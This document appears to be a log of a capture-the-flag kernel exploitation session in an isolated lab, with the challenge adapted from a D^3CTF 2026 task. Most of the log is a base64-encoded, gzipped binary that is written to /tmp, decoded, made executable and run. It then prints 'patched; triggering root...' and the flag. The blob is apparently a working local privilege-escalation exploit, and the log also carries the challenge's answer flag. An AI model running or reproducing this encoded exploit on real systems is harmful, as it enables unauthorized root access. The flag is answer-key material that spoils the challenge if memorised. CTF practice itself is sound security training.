@@ -1,0 +1,54 @@
+Phantom-Relay-Blackout | BURAQ isolated lab
+FRAME 1886e16040575432 fa423c1c7a186e2f2fdc444bd01069d8bcefb518a70b4eb9
+Submit the recovered frame as hexadecimal:
+FRAME 8f2034d4e5cb8f4f a5bca0d85d95f01a6c63a416d3f6348ee5184476e2f64761
+Submit SHA256 of the two recovered frames concatenated in transmission order (raw bytes), as hexadecimal:
+Relay accepted. Starting isolated guest.
+BURAQ // PWN
+Phantom-Relay-Blackout
+Restricted guest session. Recover the instance flag.
+Adapted from D^3CTF 2026 d3kbus-revenge; original author: arttnba3 / L-team x El3ctronic x D^3CTF.
+
+Boot took 33.32 seconds
+
+sh: can't access tty; job control turned off
+~ $ 
+~ $ id
+uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+~ $ cat > /tmp/e.b64 <<'EOF'
+> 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
+> EOF
+~ $ base64 -d /tmp/e.b64 | gunzip > /tmp/e; chmod +x /tmp/e; md5sum /tmp/e
+6733cab113645f8edec59a17a95477b1  /tmp/e
+~ $ 
+[local md5] 6733cab113645f8edec59a17a95477b1
+/tmp/e
+patched; triggering root...
+Killed
+TAS{0DE9C6FD39DB8C7A6043D58CEF1A3E9B607431CBD4CBA74E20CB0827C65CA7FF}
+[FLAG] TAS{0DE9C6FD39DB8C7A6043D58CEF1A3E9B607431CBD4CBA74E20CB0827C65CA7FF}
